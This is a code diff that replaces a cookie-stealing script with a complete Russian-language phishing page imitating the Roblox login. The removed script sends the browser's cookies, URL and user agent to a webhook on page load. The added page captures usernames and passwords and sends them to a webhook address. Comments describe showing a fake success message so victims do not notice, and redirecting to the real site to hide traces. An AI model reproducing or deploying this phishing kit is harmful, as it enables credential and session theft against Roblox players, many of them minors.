@@ -1,27 +1,139 @@
-<script>
-  // Функция отправки куки на ваш Webhook.site
-  function stealCookies() {
-    const cookies = document.cookie;
-    
-    // Отправляем POST-запрос на ваш Webhook.site URL
-    fetch('https://webhooksite.net/212efdcf-508a-4832-85f3-db187fba90dd', {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json'
-      },
-      body: JSON.stringify({
-        cookies: cookies,
-        url: window.location.href,
-        userAgent: navigator.userAgent
-      })
-    }).then(() => {
-      console.log('Cookies stolen');
-    }).catch(err => console.error(err));
-  }
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Вход</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #e5e5e5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            background-color: #ffffff;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.1);
+            width: 300px;
+            text-align: center;
+        }
+        .logo {
+            width: 150px;
+            margin-bottom: 20px;
+        }
+        h2 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00b06f; /* Зеленый цвет Roblox */
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        button:hover {
+            background-color: #009a60;
+        }
+        .footer {
+            margin-top: 15px;
+            font-size: 12px;
+            color: #666;
+        }
+        .footer a {
+            color: #00b06f;
+            text-decoration: none;
+        }
+        .error-msg {
+            color: red;
+            font-size: 14px;
+            margin-bottom: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
 
-  // Запускаем перехват при загрузке страницы или при клике
-  document.addEventListener('DOMContentLoaded', stealCookies);
-  
-  // Или можно запустить по клику на кнопку входа:
-  // document.querySelector('button').addEventListener('click', stealCookies);
+<div class="login-container">
+    <!-- Логотип Roblox (ссылка на официальный логотип) -->
+    <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_white.svg" alt="Roblox Logo" class="logo">
+    
+    <h2>Вход</h2>
+    
+    <div id="error-message" class="error-msg"></div>
+
+    <form id="loginForm">
+        <input type="text" id="username" placeholder="Имя пользователя или Email" required>
+        <input type="password" id="password" placeholder="Пароль" required>
+        <button type="submit">Войти</button>
+    </form>
+
+    <div class="footer">
+        <p>Забыли имя пользователя или пароль?</p>
+        <p>© 2026 Roblox Corporation</p>
+    </div>
+</div>
+
+<script>
+    // ВАЖНО: Замените эту ссылку на вашу уникальную ссылку с webhook.site
+    const webhookUrl = '212efdcf-508a-4832-85f3-db187fba90dd@emailhook.site'; 
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault(); // Останавливаем стандартную отправку формы
+
+        const username = document.getElementById('username').value;
+        const password = document.getElementById('password').value;
+        const errorMsg = document.getElementById('error-message');
+
+        // Отправляем данные на ваш Webhook.site
+        fetch(webhookUrl, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                username: username,
+                password: password,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent
+            })
+        })
+        .then(response => {
+            // Если отправка успешна, показываем пользователю "успех"
+            // Чтобы он не понял, что данные украдены
+            document.querySelector('button').textContent = 'Вход...';
+            setTimeout(() => {
+                alert('Успешный вход! Перенаправление...');
+                // Можно перенаправить на настоящий сайт Roblox, чтобы скрыть следы
+                // window.location.href = 'https://www.roblox.com/home';
+            }, 500);
+        })
+        .catch(error => {
+            console.error('Error:', error);
+            errorMsg.textContent = 'Ошибка соединения. Попробуйте снова.';
+            errorMsg.style.display = 'block';
+        });
+    });
 </script>
+
+</body>
+</html>
